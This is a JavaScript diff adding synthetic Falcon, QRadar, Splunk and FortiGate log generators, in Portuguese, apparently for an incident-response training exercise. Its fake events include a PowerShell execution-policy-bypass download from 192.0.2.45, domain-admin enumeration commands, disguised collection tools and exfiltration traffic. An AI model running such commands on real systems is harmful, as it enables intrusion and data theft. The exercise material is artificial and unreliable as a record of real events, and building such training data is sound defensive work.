@@ -428,4 +428,80 @@ add('d4-qradar-offenses', 4, 'IBM QRadar', 'Offenses de 06/11', 'clue-b', [
   return render(h, rows.map((x, i) => raw(i, x)), { pre: 'ID    | Descrição                                                                  | Mag | Origem                    | Início      | Eventos | Status' });
 });
 
+// ---------------------------------------------------------------- Formatos mais próximos do real
+add('d2-falcon-json', 2, 'CrowdStrike Falcon', 'Event search (JSON bruto): wks-log-0231, 03/11 02:15 a 02:50', 'core', [
+  'Falcon > Investigate > Event search | ComputerName=WKS-LOG-0231 | 2026-11-03 02:15 a 02:50 | formato: JSON (um evento por linha)',
+  'Campos principais: event_simpleName, UserName, ImageFileName, CommandLine, ParentBaseFileName, SHA256HashData, RemoteAddressIP4',
+], (h) => {
+  const o = []; const aid = 'a1b2c3d4e5f60718293a4b5c6d7e8f90';
+  const ev = (t, name, f) => o.push(raw(t, JSON.stringify({ aid, ComputerName: 'WKS-LOG-0231', timestamp: String(t + 3 * 3600000), event_simpleName: name, ...f })));
+  const vol = '\\Device\\HarddiskVolume3';
+  const pr = (t, img, cmd, parent, user = 'jsilva') => ev(t, 'ProcessRollup2', { UserName: user, ImageFileName: vol + img, CommandLine: cmd, ParentBaseFileName: parent, SHA256HashData: hex(64), TargetProcessId_decimal: String(int(2000, 9000)), ProcessStartTime_decimal: String((t + 3 * 3600000) / 1000) });
+  ev(T(3, 2, 19, 13), 'UserLogon', { UserName: 'jsilva', LogonType_decimal: '10', RemoteAddressIP4: '10.99.0.14', LogonDomain: 'ATLANTICA' });
+  pr(T(3, 2, 23, 5), '\\Windows\\System32\\whoami.exe', 'whoami /all', 'cmd.exe');
+  pr(T(3, 2, 24, 29), '\\Windows\\System32\\nltest.exe', 'nltest /dclist:atlantica.local', 'cmd.exe');
+  pr(T(3, 2, 25, 0), '\\Windows\\System32\\net.exe', 'net group "Domain Admins" /domain', 'cmd.exe');
+  pr(T(3, 2, 25, 38), '\\Windows\\System32\\net.exe', 'net group "Enterprise Admins" /domain', 'cmd.exe');
+  pr(T(3, 2, 31, 8), '\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe', 'powershell -ep bypass -c "iwr http://192.0.2.45/a.zip -OutFile C:\\Users\\Public\\a.zip"', 'cmd.exe');
+  ev(T(3, 2, 31, 9), 'NetworkConnectIP4', { UserName: 'jsilva', ContextBaseFileName: 'powershell.exe', RemoteAddressIP4: A.c2, RemotePort: '80', LocalAddressIP4: A.pivotIp, Protocol: '6' });
+  ev(T(3, 2, 31, 12), 'NewExecutableWritten', { UserName: 'jsilva', TargetFileName: vol + '\\Users\\Public\\a.zip', SHA256HashData: hex(64) });
+  pr(T(3, 2, 34, 50), '\\ProgramData\\Intel\\ntupd.exe', 'ntupd.exe -f "(objectcategory=person)" -csv', 'cmd.exe');
+  pr(T(3, 2, 41, 17), '\\ProgramData\\Intel\\svchelper.exe', 'svchelper.exe -c All --zipfilename c.zip', 'cmd.exe');
+  ev(T(3, 2, 47, 3), 'NetworkConnectIP4', { UserName: 'jsilva', ContextBaseFileName: 'svchelper.exe', RemoteAddressIP4: '10.20.1.10', RemotePort: '389', LocalAddressIP4: A.pivotIp, Protocol: '6' });
+  // Legítimo: dono da máquina em outro horário, e eventos de outros usuários
+  ev(T(3, 8, 5, 40), 'UserLogon', { UserName: 'rsouza', LogonType_decimal: '2', RemoteAddressIP4: '', LogonDomain: 'ATLANTICA' });
+  pr(T(3, 8, 6, 2), '\\Program Files\\Armazena\\wms-client.exe', '"C:\\Program Files\\Armazena\\wms-client.exe"', 'explorer.exe', 'rsouza');
+  return render(h, o);
+});
+
+add('d3-qradar-events', 3, 'IBM QRadar', 'Eventos brutos (LEEF/CEF) das offenses 1041 e 1044', 'clue-b', [
+  'QRadar > Log Activity > filtro por offense | formato do payload bruto (LEEF 2.0 e CEF)', 'Offenses: 1044 (admin de domínio de origem incomum) e 1041 (volume de saída)',
+], (h) => {
+  const o = []; const lt = (t) => new Date(t).toISOString().replace('T', ' ').slice(0, 19);
+  o.push(raw(T(5, 3, 20, 11), `LEEF:2.0|Microsoft|Windows Security|N/A|4624|^|devTime=${lt(T(5, 3, 20, 11))}^devTimeFormat=yyyy-MM-dd HH:mm:ss^cat=Logon^usrName=adm.rcosta^src=${A.pivotIp}^dst=10.20.1.10^logonType=3^authPackage=NTLM^workstation=${A.box}^identHostName=dc01`));
+  o.push(raw(T(5, 3, 20, 12), `LEEF:2.0|Microsoft|Windows Security|N/A|4672|^|devTime=${lt(T(5, 3, 20, 12))}^devTimeFormat=yyyy-MM-dd HH:mm:ss^cat=Special Logon^usrName=adm.rcosta^identHostName=dc01^privileges=SeDebugPrivilege SeBackupPrivilege`));
+  o.push(raw(T(4, 9, 3, 2), `LEEF:2.0|Microsoft|Windows Security|N/A|4624|^|devTime=${lt(T(4, 9, 3, 2))}^devTimeFormat=yyyy-MM-dd HH:mm:ss^cat=Logon^usrName=adm.rcosta^src=10.20.30.7^dst=10.20.1.10^logonType=3^authPackage=Kerberos^workstation=wks-ti-0007^identHostName=dc01`));
+  for (let t = T(5, 22, 12), i = 0; i < 6; i++, t += 10 * 60000) o.push(raw(t, `CEF:0|Fortinet|FortiGate|7.2.4|00013|traffic:forward accept|3|rt=${lt(t)} src=10.20.2.20 spt=${int(40000, 60000)} dst=${A.exfil} dpt=443 proto=6 out=${int(2400, 3000)}000000 in=${int(80, 200)}000 deviceExternalId=fw-edge01 cs1=Servidores-Out cs1Label=policy`));
+  o.push(raw(T(6, 1, 10, 0), `CEF:0|Fortinet|FortiGate|7.2.4|00013|traffic:forward accept|3|rt=${lt(T(6, 1, 10))} src=10.20.4.40 spt=51044 dst=203.0.113.150 dpt=443 proto=6 out=6100000000 in=88000 deviceExternalId=fw-edge01 cs1=Backup-Cloud cs1Label=policy`));
+  return render(h, o);
+});
+
+add('d3-splunk-hunt', 3, 'Splunk (wineventlog)', 'Buscas de caça (hunting) e resultados: origens raras e horários de admin', 'clue-b', [
+  'Buscas executadas pelo time de threat hunting em 06/11. Resultados em texto (tabela exportada).',
+], () => [
+  '# Busca 1: origens de RDP raras (4624 tipo 10), 30 dias',
+  '# index=wineventlog EventCode=4624 Logon_Type=10 earliest=-30d | stats count dc(Account_Name) as contas values(Account_Name) as usuarios by Source_Network_Address | sort count | head 8',
+  '',
+  'Source_Network_Address   count   contas   usuarios',
+  '10.99.0.14               1       1        jsilva',
+  '10.99.0.88               3       1        cbarros',
+  '10.99.0.131              5       1        tlima',
+  '10.20.30.7               41      1        adm.rcosta',
+  '10.99.0.20               88      2        agomes,fcarvalho',
+  '10.99.0.45               140     1        mfernandes',
+  '',
+  '# Busca 2: logons de adm.rcosta fora de 07:00-19:00, 30 dias',
+  '# index=wineventlog EventCode=4624 Account_Name=adm.rcosta | eval h=strftime(_time,"%H") | where h<7 OR h>19 | table _time host Source_Network_Address Workstation_Name Authentication_Package',
+  '',
+  '_time                         host   Source_Network_Address   Workstation_Name   Authentication_Package',
+  '2026-11-05T03:20:11.000-03:00 dc01   10.20.30.231             DESKTOP-9QX2T1L    NTLM',
+  '2026-11-06T02:38:12.000-03:00 dc01   10.20.30.231             DESKTOP-9QX2T1L    NTLM',
+  '',
+  '# Busca 3: contas de usuário que consultaram SPNs com RC4 (0x17) em menos de 60 s',
+  '# index=wineventlog EventCode=4769 Ticket_Encryption_Type=0x17 | bucket _time span=1m | stats dc(Service_Name) as spns by _time Account_Name | where spns>5',
+  '',
+  '_time                  Account_Name              spns',
+  '2026-11-05 02:52:00    jsilva@ATLANTICA.LOCAL    9',
+  '',
+  'Observação: 10.99.0.0/24 é o pool de VPN. O usuário jsilva só tem 1 logon RDP vindo da VPN em 30 dias.',
+].join('\n'));
+
+add('d3-pentest-fw', 3, 'Splunk (network)', 'FortiGate: varredura de IP externo 192.0.2.150 (04/11, 14h a 19h)', 'noise', [
+  'index=network srcip=192.0.2.150 earliest=11/04:14:00 latest=11/04:19:30 | amostra de 36 de 2.840 eventos',
+], (h) => {
+  const o = [];
+  for (let i = 0; i < 36; i++) { const t = T(4, 14, 0) + Math.floor(R() * 5 * 3600000); const dp = pick([21, 22, 25, 80, 443, 3389, 8080, 8443]); const dst = pick(['203.0.113.10', '203.0.113.11', '203.0.113.12', '203.0.113.13', '203.0.113.14']); o.push(raw(t, `date=${dstamp(t)} time=${tstamp(t)} devname=fw-edge01 srcip=192.0.2.150 dstip=${dst} dstport=${dp} proto=6 action=${dp === 443 && dst === '203.0.113.10' ? 'accept' : 'deny'} policy="${dp === 443 && dst === '203.0.113.10' ? 'Publicacao-VPN' : 'Deny-Inbound'}"`)); }
+  return render(h, o, { post: 'Resumo: 2.791 negados e 49 aceitos, todos HTTPS para 203.0.113.10 (página de login). Nenhuma requisição ao endpoint /oauth/idp e nenhum SessionId reutilizado.' });
+});
+
 module.exports = { docs };
